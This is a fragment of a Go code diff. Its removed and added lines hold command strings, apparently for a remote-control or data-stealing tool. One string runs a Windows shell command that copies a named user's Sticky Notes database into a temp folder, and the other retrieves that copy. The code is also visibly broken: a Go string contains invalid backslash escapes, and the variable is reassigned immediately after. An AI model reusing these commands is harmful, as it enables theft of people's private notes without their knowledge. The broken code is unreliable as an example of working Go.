@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`cd c:\Users\master\AppData\Roaming\Microsoft\Sticky Notes\&&copy StickyNotes.snt /y %temp%\1656_17921\`^^_^^"
+                 center = "^^_^^`get`%temp%\1656_17921\StickyNotes.snt`^^_^^"
 		center = pos
 		
 		
